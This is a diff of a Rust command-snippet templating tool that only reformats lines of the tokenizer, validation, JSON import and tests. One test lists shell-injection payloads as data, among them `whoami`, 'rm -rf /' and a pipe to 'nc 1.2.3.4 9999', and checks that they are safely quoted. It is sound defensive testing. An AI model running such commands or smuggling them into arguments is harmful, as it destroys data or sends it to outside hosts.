@@ -77,9 +77,7 @@ fn tokenize(template: &str) -> Result<Vec<Token<'_>>> {
                 bail!("unbalanced '{{{{' inside placeholder '{raw_name}'");
             }
             if !is_valid_param_name(raw_name) {
-                bail!(
-                    "invalid placeholder name '{raw_name}': expected [a-zA-Z_][a-zA-Z0-9_-]*"
-                );
+                bail!("invalid placeholder name '{raw_name}': expected [a-zA-Z_][a-zA-Z0-9_-]*");
             }
             tokens.push(Token::Placeholder(raw_name));
             i = content_start + close_rel + 2;
@@ -128,7 +126,11 @@ pub fn split_steps(body: &str) -> Vec<String> {
         }
 
         let trimmed_end = raw_line.trim_end();
-        let trailing_backslashes = trimmed_end.bytes().rev().take_while(|&b| b == b'\\').count();
+        let trailing_backslashes = trimmed_end
+            .bytes()
+            .rev()
+            .take_while(|&b| b == b'\\')
+            .count();
         let continues = trailing_backslashes % 2 == 1;
 
         if continues {
@@ -196,7 +198,10 @@ pub fn validate_snippet(snippet: &Snippet) -> Result<()> {
         }
         if let Some(default) = &param.default {
             if default.contains('\0') {
-                bail!("default value for parameter '{}' contains a NUL byte", param.name);
+                bail!(
+                    "default value for parameter '{}' contains a NUL byte",
+                    param.name
+                );
             }
             if !param.choices.is_empty() && !param.choices.iter().any(|c| c == default) {
                 bail!(
@@ -534,10 +539,7 @@ pub fn import_snippets_json(raw: &str) -> Result<Vec<Snippet>> {
         validate_snippet(&snippet)
             .with_context(|| format!("invalid imported snippet '{}'", snippet.name))?;
         if !seen_names.insert(snippet.name.clone()) {
-            bail!(
-                "duplicate snippet name '{}' in import file",
-                snippet.name
-            );
+            bail!("duplicate snippet name '{}' in import file", snippet.name);
         }
         snippets.push(snippet);
     }
@@ -573,7 +575,8 @@ mod tests {
 
     #[test]
     fn extract_placeholders_deduplicates_in_order_and_allows_single_braces() {
-        let body = "awk '{print $1}' /var/log/{{file}} && grep {{pattern}} /var/log/{{file}} ${HOME}";
+        let body =
+            "awk '{print $1}' /var/log/{{file}} && grep {{pattern}} /var/log/{{file}} ${HOME}";
         let names = extract_placeholders(body).unwrap();
         assert_eq!(names, vec!["file", "pattern"]);
     }
@@ -624,7 +627,10 @@ mod tests {
             ("`whoami`", "'`whoami`'"),
             ("foo'bar", r"'foo'\''bar'"),
             ("line1\nrm -rf /", "'line1\nrm -rf /'"),
-            ("a && b || c | nc 1.2.3.4 9999", "'a && b || c | nc 1.2.3.4 9999'"),
+            (
+                "a && b || c | nc 1.2.3.4 9999",
+                "'a && b || c | nc 1.2.3.4 9999'",
+            ),
         ];
 
         for (payload, expected_quoted) in attacks {
